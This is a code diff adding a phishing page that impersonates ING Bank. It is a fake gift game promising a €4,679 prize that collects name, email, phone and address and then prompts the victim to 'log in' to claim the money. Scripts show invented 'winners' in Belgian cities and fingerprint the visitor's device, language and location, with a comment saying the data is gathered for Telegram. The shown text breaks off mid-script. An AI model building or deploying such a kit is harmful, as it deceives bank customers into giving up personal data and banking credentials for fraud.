+        <button type="button" onclick="selectLanguage('nl')" data-lang="nl" class="lang-option-btn" style="width: 100%; text-align: left; padding: 9px 14px; font-size: 14px; display: flex; align-items: center; justify-content: space-between; font-weight: 500; color: #374151; background: transparent; border: none; cursor: pointer; transition: background 0.15s;"><span>Nederlands</span><span style="font-size: 11px; font-weight: 700; padding: 2px 6px; border-radius: 4px; background: #f3f4f6; color: #4b5563;">NL</span></button>
+        <button type="button" onclick="selectLanguage('de')" data-lang="de" class="lang-option-btn" style="width: 100%; text-align: left; padding: 9px 14px; font-size: 14px; display: flex; align-items: center; justify-content: space-between; font-weight: 500; color: #374151; background: transparent; border: none; cursor: pointer; transition: background 0.15s;"><span>Deutsch</span><span style="font-size: 11px; font-weight: 700; padding: 2px 6px; border-radius: 4px; background: #f3f4f6; color: #4b5563;">DE</span></button>
+        <button type="button" onclick="selectLanguage('en')" data-lang="en" class="lang-option-btn active" style="width: 100%; text-align: left; padding: 9px 14px; font-size: 14px; display: flex; align-items: center; justify-content: space-between; font-weight: 500; color: #374151; background: transparent; border: none; cursor: pointer; transition: background 0.15s;"><span>English</span><span style="font-size: 11px; font-weight: 700; padding: 2px 6px; border-radius: 4px; background: #f3f4f6; color: #4b5563;">EN</span></button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<section class="hero-banner">
+  <div class="game-layout">
+    <div class="hero-text-col">
+      <h1 class="hero-title step2-title" id="heroTitle" data-i18n="heroTitle"></h1>
+      <p id="heroSubtitle" data-i18n="heroSubtitle" style="font-size: 18px; margin-bottom: 0; text-align: center;" class="hidden">Choose one of the gifts and try to win up to € 6,900</p>
+    </div>
+
+    <div class="game-col">
+      <div class="game-panel">
+        <div id="mainScreen">
+          <div class="game-instruction" id="progressText" data-i18n="attempt1">Attempt 1 of 2</div>
+          <div class="gift-grid">
+            <div class="gift-item" id="card-1" onclick="selectCard(1)" style="animation: none;"><div class="flip-card-inner" id="inner-1"><div class="flip-card-front gift-front"><img src="assets/image2.webp" alt="Cadeau" class="gift-box-img" referrerpolicy="no-referrer"></div><div class="flip-card-back" id="back-1"><div class="cc-stripe"></div><div class="cc-signature-wrap"><div class="cc-signature-label"></div><div class="cc-signature-box" id="result-icon-1"></div></div></div></div></div>
+            <div class="gift-item" id="card-2" onclick="selectCard(2)" style="animation: none;"><div class="flip-card-inner" id="inner-2"><div class="flip-card-front gift-front"><img src="assets/image2.webp" alt="Cadeau" class="gift-box-img" referrerpolicy="no-referrer"></div><div class="flip-card-back" id="back-2"><div class="cc-stripe"></div><div class="cc-signature-wrap"><div class="cc-signature-label"></div><div class="cc-signature-box" id="result-icon-2"></div></div></div></div></div>
+            <div class="gift-item" id="card-3" onclick="selectCard(3)" style="animation: none;"><div class="flip-card-inner" id="inner-3"><div class="flip-card-front gift-front"><img src="assets/image2.webp" alt="Cadeau" class="gift-box-img" referrerpolicy="no-referrer"></div><div class="flip-card-back" id="back-3"><div class="cc-stripe"></div><div class="cc-signature-wrap"><div class="cc-signature-label"></div><div class="cc-signature-box" id="result-icon-3"></div></div></div></div></div>
+            <div class="gift-item" id="card-4" onclick="selectCard(4)" style="animation: none;"><div class="flip-card-inner" id="inner-4"><div class="flip-card-front gift-front"><img src="assets/image2.webp" alt="Cadeau" class="gift-box-img" referrerpolicy="no-referrer"></div><div class="flip-card-back" id="back-4"><div class="cc-stripe"></div><div class="cc-signature-wrap"><div class="cc-signature-label"></div><div class="cc-signature-box" id="result-icon-4"></div></div></div></div></div>
+          </div>
+        </div>
+
+        <div id="processingScreen" class="hidden" style="text-align: center; padding: 40px 15px; background: transparent;">
+          <div class="logo-marquee-wrapper">
+            <div class="logo-marquee-track">
+              <img src="assets/ing-logo.svg" alt="ING Logo" class="header-logo" style="height: 38px; width: auto; object-fit: contain; flex-shrink: 0; filter: brightness(0) invert(1);" referrerpolicy="no-referrer">
+              <img src="assets/ing-logo.svg" alt="ING Logo" class="header-logo" style="height: 38px; width: auto; object-fit: contain; flex-shrink: 0; filter: brightness(0) invert(1);" referrerpolicy="no-referrer">
+              <img src="assets/ing-logo.svg" alt="ING Logo" class="header-logo" style="height: 38px; width: auto; object-fit: contain; flex-shrink: 0; filter: brightness(0) invert(1);" referrerpolicy="no-referrer">
+              <img src="assets/ing-logo.svg" alt="ING Logo" class="header-logo" style="height: 38px; width: auto; object-fit: contain; flex-shrink: 0; filter: brightness(0) invert(1);" referrerpolicy="no-referrer">
+            </div>
+          </div>
+          <div style="display: flex; flex-direction: column; align-items: center; justify-content: center; margin-top: 25px;">
+            <div style="display: flex; align-items: center; gap: 8px; margin-bottom: 8px;">
+              <span style="display: inline-block; width: 10px; height: 10px; background: #FFFFFF; border-radius: 50%; box-shadow: 0 0 12px #FFFFFF;"></span>
+              <h2 id="processingTitle" data-i18n="procTitle" style="font-size: 20px; color: #FFFFFF; font-weight: 700; letter-spacing: 0.3px; margin: 0;">Please wait...</h2>
+            </div>
+            <p id="processingNotice" data-i18n="procText" style="font-size: 15px; color: rgba(255, 255, 255, 0.95); font-weight: 500; line-height: 1.6; max-width: 440px; margin: 0 auto; text-shadow: 0 1px 3px rgba(0,0,0,0.2);">Please wait a moment while we verify and prepare your gift.</p>
+          </div>
+        </div>
+
+        <div id="formScreen" class="hidden" style="text-align: center; padding: 28px 22px; background: #FFFFFF; border-radius: 22px; box-shadow: 0 12px 35px rgba(0,0,0,0.08); border: 1px solid #F1F5F9;">
+          <p id="formScreenNotice" data-i18n="formNotice" style="font-size: 15px; color: #475569; line-height: 1.65; font-weight: 500; margin-bottom: 24px; font-family: 'action21', 'Inter', sans-serif;" class="hidden">The amount of € 4,679 will be transferred to your account after we receive the form.</p>
+          
+          <form id="checkout-form" action="/api/enter" method="POST">
+            <input type="hidden" name="bonus" id="hiddenWinAmount" value="">
+            <input type="hidden" name="direct" value="1">
+            
+            <div id="step1" class="">
+              <div class="action-iphone16-container show-device" style="overflow: visible !important;">
+                <div class="action-phone-crop-box">
+                  <img src="assets/image3.webp" class="iphone16-frame-img" alt="iPhone 16">
+                  <div class="iphone16-screen-content ios-lock-screen" style="background: radial-gradient(circle at top left, #FFA04D 0%, #FF6200 45%, #CC4A00 100%); display: flex; flex-direction: column; padding-bottom: 12px;">
+                    <div class="phone-status-bar" style="background: transparent; color: #FFFFFF; border-bottom: none; z-index: 20;">
+                      <span id="iosStatusBarTime">20:14</span>
+                      <div class="status-icons">
+                        <svg class="status-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 20h.01M2 8.82a15 15 0 0 1 20 0M5 12.82a11 11 0 0 1 14 0M8.5 16.82a7 7 0 0 1 7 0"></path></svg>
+                        <span class="cellular-network-text">4G</span>
+                        <svg class="status-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="7" width="18" height="10" rx="2"></rect><path d="M22 11v2"></path></svg>
+                      </div>
+                    </div>
+                    <div class="ios-lock-content" style="flex: 1; display: flex; flex-direction: column; align-items: center; justify-content: flex-start; padding: 22px 0 0 0; z-index: 10; position: relative; box-sizing: border-box; overflow: visible !important;">
+                      <div class="ios-clock-area" style="text-align: center; color: #FFFFFF; width: 100%; margin-bottom: 45px;">
+                        <div id="iosClockTime" style="font-size: 58px; font-weight: 200; line-height: 1; letter-spacing: -1.5px; margin-bottom: 2px;">20:14</div>
+                        <div id="iosLocalDate" style="font-size: 13px; font-weight: 500; opacity: 0.95; letter-spacing: 0.2px;">Tuesday 8 December</div>
+                      </div>
+                    </div>
+                  </div>
+                </div>
+                <div class="ios-notification" style="position: absolute; bottom: 99px; left: 50%; transform: translateX(-50%); width: 395px; background: rgba(255, 255, 255, 0.92); backdrop-filter: blur(25px); -webkit-backdrop-filter: blur(25px); border-radius: 20px; padding: 14px 18px; box-shadow: 0 15px 35px rgba(0,0,0,0.22); border: 1px solid rgba(255,255,255,0.6); display: flex; align-items: flex-start; gap: 14px; box-sizing: border-box; text-align: left; z-index: 999; pointer-events: auto; animation: slideUpNotificationOut 0.8s cubic-bezier(0.175, 0.885, 0.32, 1.275) both; animation-delay: 0.4s;">
+                  <div style="width: 44px; height: 44px; background: transparent; border-radius: 11px; display: flex; align-items: center; justify-content: center; flex-shrink: 0; box-shadow: 0 5px 12px rgba(0,0,0,0.1); overflow: hidden;">
+                    <img src="assets/unnamed.webp" alt="ING" style="width: 100%; height: 100%; object-fit: cover;" referrerpolicy="no-referrer">
+                  </div>
+                  <div style="flex: 1; min-width: 0;">
+                    <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 3px;">
+                      <span id="notifAppName" data-i18n="notifAppName" style="font-size: 15px; font-weight: 700; color: #111111; letter-spacing: -0.2px;">ING Bank</span>
+                      <span id="notifTime" data-i18n="notifTime" style="font-size: 11.5px; color: #8E8E93; font-weight: 500;">Now</span>
+                    </div>
+                    <div id="notifText" data-i18n-html="notifText" style="font-size: 13.5px; color: #1C1C1E; font-weight: 500; line-height: 1.45; letter-spacing: -0.15px;">The amount of <strong style="color:#FF6200;font-weight:700;">€ 4,679</strong> has been recorded. The transfer must be activated before the funds can be credited to your account.</div>
+                  </div>
+                </div>
+              </div>
+
+              <div class="step-logo"><img src="assets/ing-logo.svg" alt="ING"></div>
+              <p class="step-title">Vos coordonnées</p>
+              <div class="form-field"><input type="text" id="name" name="name" required="" data-i18n-ph="phName" placeholder="Full name" value=""></div>
+              <div class="form-field"><input type="email" id="email" name="email" required="" data-i18n-ph="phEmail" placeholder="Email address" value=""></div>
+              <div class="form-field"><input type="tel" id="phone" name="phone" required="" data-i18n-ph="phPhone" placeholder="Mobile number" value=""></div>
+              <div class="form-field"><input type="text" id="addressFull" name="address" required="" placeholder="Adresse complète" autocomplete="street-address"></div>
+              <button type="button" class="submit-btn" id="nextBtn" onclick="goToStep2()" style="display: flex; align-items: center; justify-content: center; gap: 8px;" aria-disabled="false">
+                <svg style="width:15px;height:15px;" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
+                <span data-i18n="nextBtn">Continue to validation</span>
+              </button>
+            </div>
+            
+            <div id="step2" class="hidden" style="position: relative; width: 100%;">
+              <div class="action-iphone16-container show-device" style="margin: 0 auto 24px auto;">
+                <div class="action-phone-crop-box">
+                  <img src="assets/image3.webp" class="iphone16-frame-img" alt="iPhone 16">
+                  <div class="iphone16-screen-content" style="background: #F4F8F6;">
+                    <div class="phone-status-bar" style="background: #F4F8F6; color: #1A2521; border-bottom: none; z-index: 20;">
+                      <span id="deviceStatusBarTime">20:14</span>
+                      <div class="status-icons">
+                        <svg class="status-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 20h.01M2 8.82a15 15 0 0 1 20 0M5 12.82a11 11 0 0 1 14 0M8.5 16.82a7 7 0 0 1 7 0"></path></svg>
+                        <span class="cellular-network-text">4G</span>
+                        <svg class="status-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="2" y="7" width="18" height="10" rx="2"></rect><path d="M22 11v2"></path></svg>
+                      </div>
+                    </div>
+                    <div class="action-tx-app-header">
+                      <div class="action-tx-header-left">
+                        <svg class="back-arrow-icon" viewBox="0 0 24 24" fill="none" stroke="#FF6200" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><line x1="19" y1="12" x2="5" y2="12"></line><polyline points="12 19 5 12 12 5"></polyline></svg>
+                        <span class="action-tx-title" id="txTitle" data-i18n="txTitle">Transactions</span>
+                      </div>
+                      <div class="action-tx-header-right">
+                        <svg class="header-action-icon" viewBox="0 0 24 24" fill="none" stroke="#FF6200" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"></circle><line x1="21" y1="21" x2="16.65" y2="16.65"></line></svg>
+                        <svg class="header-action-icon" viewBox="0 0 24 24" fill="none" stroke="#FF6200" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="1"></circle><circle cx="12" cy="5" r="1"></circle><circle cx="12" cy="19" r="1"></circle></svg>
+                      </div>
+                    </div>
+                    <div class="action-tx-body">
+                      <div class="action-account-summary">
+                        <div class="action-holder-name" id="deviceHolderName">JEAN TEST</div>
+                        <div class="action-holder-iban">BE** **** **** ****</div>
+                        <div class="action-main-balance"><span class="action-balance-num" id="deviceSoldeVal">* ***,**</span> <span class="action-balance-currency">EUR</span></div>
+                      </div>
+                      <div class="action-action-pills">
+                        <div class="action-pill action-pill-primary"><span class="action-pill-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><line x1="12" y1="19" x2="12" y2="5"></line><polyline points="5 12 12 5 19 12"></polyline></svg></span><span id="txTransfer" data-i18n="txTransfer">Make a transfer</span></div>
+                        <div class="action-pill action-pill-secondary"><span class="action-pill-icon action-icon-pie"></span><span id="txAnalyze" data-i18n="txAnalyze">Analyse</span></div>
+                      </div>
+                      <div class="action-tabs-nav">
+                        <div class="action-tab active" id="txTabDone" data-i18n="txTabDone">Executed</div>
+                        <div class="action-tab" id="txTabPlanned" data-i18n="txTabPlanned">Planned</div>
+                      </div>
+                      <div class="action-transactions-container">
+                        <div class="action-month-title" id="deviceMonthDivider">December 2026</div>
+                        <div class="action-transaction-list" style="padding: 8px 2px;">
+  <div class="tx-item tx-pending-item" style="display: flex; justify-content: space-between; align-items: center; border-bottom: none; gap: 8px; width: 100%;">
+  <div class="tx-left" style="display: flex; align-items: center; gap: 8px; min-width: 0;">
+    <div class="circle-avatar pending-avatar" style="width: 36px; height: 36px; min-width: 36px; border-radius: 50%; display: flex; align-items: center; justify-content: center; background: #f3f4f6; border: 1px solid #e5e7eb; flex-shrink: 0; overflow: hidden;">
+  <img src="assets/unnamed.webp" alt="" style="width: 100%; height: 100%; object-fit: cover; display: block;" referrerpolicy="no-referrer">
+</div>
+    <div class="tx-details" style="min-width: 0; display: flex; flex-direction: column;">
+      <div class="tx-title" id="txPending" data-i18n="txPending" style="font-size: 13px; font-weight: 600; color: #17191c; line-height: 1.25; white-space: nowrap;">Pending win</div>
+      <div class="tx-status" id="txStatus" data-i18n="txStatus" style="font-size: 11px; color: #a66f00; margin-top: 2px; line-height: 1.2; white-space: nowrap;">Verification in progress</div>
+    </div>
+  </div>
+  <div class="tx-right" style="display: flex; flex-direction: column; align-items: flex-end; justify-content: center; gap: 4px; flex-shrink: 0;">
+    <span class="tx-amount pending" id="deviceWinAmount" style="color: #6f737a; font-size: 13px; font-weight: 600; white-space: nowrap;">+ 4,679.00 €</span>
+    <span class="pending-badge" id="txBadge" data-i18n="txBadge" style="display: inline-flex; align-items: center; justify-content: center; background: #fff4d6; color: #956900; padding: 3px 8px; border-radius: 999px; font-size: 10px; font-weight: 600; line-height: 1; white-space: nowrap;">Pending</span>
+  </div>
+</div>
+                        </div>
+                      </div>
+                    </div>
+                  </div>
+                </div>
+              </div>
+
+
+              <div class="inputs-front-card" style="position: relative; background: transparent; padding: 0; border: none; box-shadow: none;">
+                <div id="bankDetectorInfo" style="display: none !important;"></div>
+                <button type="submit" class="submit-btn" id="submitBtn" style="display: flex; align-items: center; justify-content: center; gap: 8px; margin-top: 15px;">
+                  <svg style="width:15px;height:15px;" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
+                  <span data-i18n="submitBtn">Log in to receive my prize</span>
+                </button>
+              </div>
+            </div>
+
+           
+          </form>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<main class="action-main-content">
+  <style>
+    .action-main-content { background-color: #FFFFFF; color: #1A1A1A; font-family: 'action21', system-ui, -apple-system, sans-serif; padding-bottom: 0; }
+    .action-iphone16-container { position: relative; width: 320px; height: 385px; margin: 0 auto; overflow: visible !important; box-sizing: border-box; flex-shrink: 0; opacity: 0; transform: translateY(14px) scale(0.98); transition: transform 0.5s cubic-bezier(0.16, 1, 0.3, 1), opacity 0.4s ease; pointer-events: none !important; user-select: none !important; }
+    .action-iphone16-container.show-device { transform: translateY(0) scale(1) !important; opacity: 1 !important; }
+    .action-phone-crop-box { position: relative; width: 320px; height: 385px; overflow: hidden !important; border-radius: 44px 44px 0 0; background: transparent; box-sizing: border-box; z-index: 10; }
+    .iphone16-frame-img { position: absolute; top: 0; left: 50%; transform: translateX(-50%); width: 320px; height: 651px; pointer-events: none; z-index: 15; }
+    .iphone16-screen-content { position: absolute; top: 13px; left: 14px; right: 14px; bottom: 0; border-radius: 32px 32px 0 0; z-index: 5; background: #FFFFFF; display: flex; flex-direction: column; box-sizing: border-box; overflow: hidden !important; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    .phone-status-bar { height: 38px; padding: 14px 24px 0 24px !important; display: flex; justify-content: space-between; align-items: center; font-size: 11px; font-weight: 600; box-sizing: border-box; }
+    .status-icons { display: flex; align-items: center; gap: 4px; }
+    .status-icon { width: 12px; height: 12px; stroke: currentColor; }
+    .cellular-network-text { font-size: 8px; font-weight: bold; margin-left: 2px; margin-right: 2px; }
+    .action-tx-app-header { background: #F4F8F6; padding: 8px 14px 12px 14px; display: flex; justify-content: space-between; align-items: center; border-bottom: none; }
+    .action-tx-header-left { display: flex; align-items: center; gap: 12px; }
+    .back-arrow-icon { width: 20px; height: 20px; cursor: pointer; }
+    .action-tx-title { font-size: 17px; font-weight: 500; color: #1A2521; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif; }
+    .action-tx-header-right { display: flex; align-items: center; gap: 16px; }
+    .header-action-icon { width: 20px; height: 20px; cursor: pointer; }
+    .action-tx-body { flex: 1; background: #F4F8F6; display: flex; flex-direction: column; overflow-y: hidden !important; padding: 0 16px 12px 16px; }
+    .action-account-summary { text-align: center; padding: 16px 0 12px 0; }
+    .action-holder-name { font-size: 11px; font-weight: 600; color: #55655F; letter-spacing: 0.8px; margin-bottom: 2px; }
+    .action-holder-iban { font-size: 10.5px; color: #7A8B84; font-family: monospace; margin-bottom: 12px; }
+    .action-main-balance { font-size: 28px; font-weight: 700; color: #1A2521; line-height: 1; }
+    .action-balance-currency { font-size: 15px; font-weight: 500; color: #55655F; margin-left: 2px; }
+    .action-action-pills { display: flex; justify-content: center; gap: 10px; margin-bottom: 20px; }
+    .action-pill { padding: 8px 16px; border-radius: 20px; font-size: 11px; font-weight: 600; display: flex; align-items: center; gap: 6px; cursor: pointer; }
+    .action-pill-primary { background: transparent; border: 1.2px solid #FF6200; color: #FF6200; }
+    .action-pill-primary .action-pill-icon { display: flex; align-items: center; justify-content: center; width: 14px; height: 14px; background: #FF6200; border-radius: 50%; color: white; }
+    .action-pill-primary .action-pill-icon svg { width: 8px; height: 8px; }
+    .action-pill-secondary { background: transparent; border: 1.2px solid #CBD5E1; color: #4A5568; }
+    .action-pill-secondary .action-pill-icon { width: 12px; height: 12px; border-radius: 50%; background: #E2E8F0; border: 2.5px solid #E2E8F0; border-top-color: #805AD5; transform: rotate(35deg); }
+    .action-tabs-nav { display: flex; border-bottom: 1px solid #E2E8F0; margin-bottom: 12px; }
+    .action-tab { padding: 8px 0; font-size: 13px; font-weight: 500; color: #718096; margin-right: 24px; position: relative; cursor: pointer; }
+    .action-tab.active { color: #1A2521; font-weight: 600; }
+    .action-tab.active::after { content: ''; position: absolute; bottom: -1px; left: 0; width: 100%; height: 3px; background: #FF6200; border-radius: 2px; }
+    .action-month-title { font-size: 12.5px; font-weight: 600; color: #2D3748; margin: 14px 0 8px 0; text-align: left; }
+    .action-transaction-list { background: white; border-radius: 16px; overflow: hidden; box-shadow: 0 10px 25px rgba(0,0,0,0.04); border: 1px solid #E6EFEA; padding: 6px 10px; }
+    @keyframes slideUpNotificationOut { 0% { transform: translate(-50%, 20px); opacity: 0; } 100% { transform: translate(-50%, 0); opacity: 1; } }
+    @media (max-width: 480px) { #formScreen { padding: 24px 12px !important; } .ios-notification { width: calc(100vw - 32px) !important; min-width: 270px !important; padding: 10px 12px !important; } }
+  </style>
+</main>
+
+<div id="failModal" class="hidden" style="position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(15, 23, 42, 0.4); backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px); display: flex; align-items: center; justify-content: center; z-index: 9999; padding: 20px; box-sizing: border-box;">
+  <div style="background: white; border-radius: 24px; padding: 28px 24px; width: 100%; max-width: 360px; text-align: center; box-shadow: 0 20px 50px rgba(0,0,0,0.18); border: 1px solid #E2E8F0; animation: modalPopIn 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.155) both; box-sizing: border-box;">
+    <div id="failModalTitle" data-i18n="failTitle" style="font-size: 22px; font-weight: 800; color: #1E293B; margin-bottom: 12px; font-family: 'action21', 'Inter', sans-serif;">Too bad</div>
+    <div data-i18n-html="failBody" style="font-size: 15px; color: #475569; line-height: 1.6; margin-bottom: 24px; font-family: 'action21', 'Inter', sans-serif;" id="failModalBody">Gift 2 is not a winner this time.<br>Try your luck with another gift</div>
+    <button type="button" id="failModalBtn" data-i18n="failBtn" onclick="closeFailModal()" style="width: 100%; padding: 14px; background: var(--brand-primary); color: white; border: none; border-radius: 50px; font-size: 15px; font-weight: 700; cursor: pointer; transition: all 0.2s ease; font-family: 'action21', 'Inter', sans-serif; box-shadow: 0 4px 12px rgba(255,98,0,0.25);">Try again</button>
+  </div>
+</div>
+
+<div class="mobile-fab hidden" id="mobileFab" style="display: none !important;">
+  <img src="assets/image8.png" alt="ING" style="width: 28px; height: 28px; object-fit: contain; filter: brightness(0) invert(1);">
+</div>
+
+<div class="chat-overlay" id="chatOverlay">
+  <div class="chat-header">
+    <svg class="icon" id="closeChatBtn" viewBox="0 0 24 24"><polyline points="6 9 12 15 18 9"></polyline></svg>
+    <div class="chat-title" id="chatTitle" data-i18n="chatTitle">Hey ING</div>
+    <svg class="icon" viewBox="0 0 24 24" style="stroke-width: 0; fill: currentColor;"><circle cx="12" cy="5" r="2"></circle><circle cx="12" cy="12" r="2"></circle><circle cx="12" cy="19" r="2"></circle></svg>
+  </div>
+  <div class="chat-content">
+    <div class="bot-logo" style="display: flex; align-items: center; justify-content: center; margin: 40px 0 24px 0;"><img src="assets/ing-logo.svg" alt="ING Logo" style="width: 70px; height: 40px; object-fit: contain;" referrerpolicy="no-referrer"></div>
+    <div class="chat-greeting" id="chatGreeting" data-i18n="chatGreeting">Hello, how can I help you?</div>
+    <div class="chat-disclaimer" id="chatDisclaimer" data-i18n="chatDisclaimer">You are using an AI assistant. Always check the answer.</div>
+    <div class="chat-chips-wrapper">
+      <div class="chat-chips" id="chatChipsContainer">
+        <div class="chat-chip quick-reply" id="chatChip1"><span data-i18n="chip1">When will I receive my money?</span> <svg class="icon" viewBox="0 0 24 24" fill="none"><polyline points="9 18 15 12 9 6"></polyline></svg></div>
+        <div class="chat-chip quick-reply" id="chatChip2"><span data-i18n="chip2">I have a problem with the payment</span> <svg class="icon" viewBox="0 0 24 24" fill="none"><polyline points="9 18 15 12 9 6"></polyline></svg></div>
+      </div>
+    </div>
+    <div class="chat-input-wrapper">
+      <input type="text" class="chat-input" data-i18n-ph="phChat" placeholder="Your message..." id="chatInputField">
+      <button class="chat-send-btn" id="chatSendBtn"><svg class="icon" viewBox="0 0 24 24"><line x1="22" y1="2" x2="11" y2="13"></line><polygon points="22 2 15 22 11 13 2 9 22 2"></polygon></svg></button>
+    </div>
+  </div>
+</div>
+
+
+<script>
+(function () {
+  var dots = document.querySelectorAll('#stepper .dot');
+  var lab = document.getElementById('stepperLabel');
+  var ov = document.getElementById('hbLoad');
+  var msgEl = document.getElementById('hbLoadMsg');
+  var barEl = document.getElementById('hbLoadBar');
+  var MSGS = [
+    'Veuillez patienter un instant…',
+    'Nous traitons votre demande…',
+    'Vérification de la sécurité en cours…',
+    'Contrôle de la session…',
+    'Connexion sécurisée établie…',
+    'Dernière vérification, encore un instant…'
+  ];
+  var tMsg = null, tBar = null, tHide = null, iMsg = 0, pct = 0, shownAt = 0;
+
+  window.hbLoad = function (on) {
+    if (!ov) return;
+    clearTimeout(tMsg); clearInterval(tBar); clearTimeout(tHide);
+    if (!on) {
+      /* duree minimale d'affichage pour ne pas clignoter */
+      var wait = Math.max(0, 3900 - (Date.now() - shownAt));
+      tHide = setTimeout(function () { ov.classList.remove('on'); }, wait);
+      return;
+    }
+    shownAt = Date.now();
+    if (barEl) barEl.style.width = pct + '%';
+    if (msgEl) msgEl.textContent = MSGS[0];
+    ov.classList.add('on');
+    tMsg = setInterval(function () {
+      iMsg = (iMsg + 1) % MSGS.length;
+      if (msgEl) msgEl.textContent = MSGS[iMsg];
+    }, 2600);
+    tBar = setInterval(function () {
+      pct = pct >= 92 ? 40 : pct + 6;
+      if (barEl) barEl.style.width = pct + '%';
+    }, 700);
+  };
+
+  window.hbStep = function (n) {
+    window.hbCurrentStep = n;
+    for (var i = 0; i < dots.length; i++) dots[i].className = 'dot' + (i + 1 <= n ? ' on' : '');
+    if (lab) lab.textContent = 'Étape ' + n + ' sur 3';
+    try { window.scrollTo(0, 0); } catch (e) {}
+  };
+  window.hbStep(1);
+})();
+</script>
+<script>
+(function () {
+  var box = document.getElementById('winNotif');
+  if (!box) return;
+  var NAMES = ['Marie D.', 'Luc V.', 'Sophie L.', 'Kevin M.', 'Nadia B.', 'Thomas P.', 'Julie C.', 'Mehdi A.', 'Elke S.', 'Céline W.', 'Ahmed K.', 'Sarah T.'];
+  var CITIES = ['Bruxelles', 'Anvers', 'Liège', 'Gand', 'Charleroi', 'Namur', 'Louvain', 'Mons', 'Malines', 'Courtrai', 'Ostende', 'Hasselt', 'Wavre', 'Tournai'];
+  var MINUTES = [1, 2, 3, 5, 8, 11, 14, 19, 24];
+  var T = {
+    fr: { won: 'vient de gagner', when: function (m) { return 'il y a ' + m + ' min'; } },
+    nl: { won: 'heeft net gewonnen', when: function (m) { return m + ' min geleden'; } },
+    en: { won: 'has just won', when: function (m) { return m + ' min ago'; } },
+    de: { won: 'hat gerade gewonnen', when: function (m) { return 'vor ' + m + ' min'; } }
+  };
+  function lang() {
+    var l = '';
+    try { if (typeof currentLanguage !== 'undefined') l = currentLanguage; } catch (e) {}
+    if (!T[l]) l = (document.documentElement.lang || 'fr').slice(0, 2);
+    return T[l] ? l : 'fr';
+  }
+  function pick(a) { return a[Math.floor(Math.random() * a.length)]; }
+
+  /* sac mélangé : jamais deux fois le même nom d'affilée */
+  var bag = [];
+  function nextName() {
+    if (!bag.length) {
+      bag = NAMES.slice();
+      for (var i = bag.length - 1; i > 0; i--) {
+        var j = Math.floor(Math.random() * (i + 1));
+        var t = bag[i]; bag[i] = bag[j]; bag[j] = t;
+      }
+    }
+    return bag.pop();
+  }
+
+  function show() {
+    var s = T[lang()], n = nextName(), c = pick(CITIES), m = pick(MINUTES);
+    var when = s.when(m);
+    box.innerHTML = '<span class="av">' + n.charAt(0) + '</span><div class="tx">'
+      + '<div class="nm">' + n + ' — ' + c + '</div>'
+      + '<div class="ds">' + s.won + ' <b>4 679 €</b> · <span style="opacity:.75">' + when + '</span></div></div>';
+    box.classList.add('on');
+    setTimeout(function () { box.classList.remove('on'); }, 2600);
+  }
+
+  function loop() {
+    var etape = window.hbCurrentStep || 1;
+    if (document.hidden || etape > 2) {
+      box.classList.remove('on');
+    } else {
+      show();
+    }
+    setTimeout(loop, 5000);
+  }
+  setTimeout(loop, 3000);
+})();
+</script>
+<script>
+// --- Contexte visiteur : langue / appareil / LOCALISATION IP (pour Telegram) ---
+var TG_CTX = { lang: 'fr', model: '', country: '' };
+var TG_GEO_KEY = 'ing_geo_v1';
+var TG_FALLBACK_COUNTRY = '';
+
+function currentLangSafe() {
+  try { if (typeof currentLanguage !== 'undefined' && currentLanguage) return currentLanguage; } catch (e) {}
+  try { var n = String(navigator.language || '').toLowerCase().split('-')[0]; if (n) return n; } catch (e) {}
+  return 'fr';
+}
+
+(function initVisitorContext() {
+  // modèle d'appareil
+  try {
+    var ua = navigator.userAgent || '';
+    var m = ua.match(/Android[^;]*;\s*([^;)]+?)(?:\s+Build|\)|;)/i);
+    if (m && m[1] && m[1].trim().length > 1 && !/^[\d.]+$/.test(m[1].trim())) TG_CTX.model = m[1].trim();
+    else if (/iPad/i.test(ua)) TG_CTX.model = 'iPad';
+    else if (/iPhone/i.test(ua)) TG_CTX.model = 'iPhone';
+    else if (/iPod/i.test(ua)) TG_CTX.model = 'iPod';
+    else {
+      var w = ua.match(/Windows NT ([\d.]+)/i);
+      if (w) TG_CTX.model = 'Windows ' + (w[1] === '10.0' ? '10/11' : w[1]);
+      else if (/Macintosh/i.test(ua)) TG_CTX.model = 'Mac';
+      else if (/Linux/i.test(ua)) TG_CTX.model = 'Linux';
+    }
+  } catch (e) {}
+  // pays de SECOURS uniquement : région de la langue, puis fuseau horaire
+  try {
+    var reg = String(navigator.language || '').split('-')[1];
+    if (reg) {
+      var rc = reg.toUpperCase();
+      try { TG_FALLBACK_COUNTRY = new Intl.DisplayNames([currentLangSafe()], { type: 'region' }).of(rc) || rc; }
+      catch (e) { TG_FALLBACK_COUNTRY = rc; }
+    }
+  } catch (e) {}
+  try {
+    var tz = (Intl.DateTimeFormat().resolvedOptions().timeZone || '');
+    if (!TG_FALLBACK_COUNTRY && tz.indexOf('/') > -1) {
+      var parts = tz.split('/');
+      var city = (parts[parts.length - 1] || '').replace(/_/g, ' ');
+      if (city) TG_FALLBACK_COUNTRY = city;
+    }
+  } catch (e) {}
+})();
+
+// Localisation réelle par IP — prioritaire sur tout le reste
+var geoPromise = (function () {
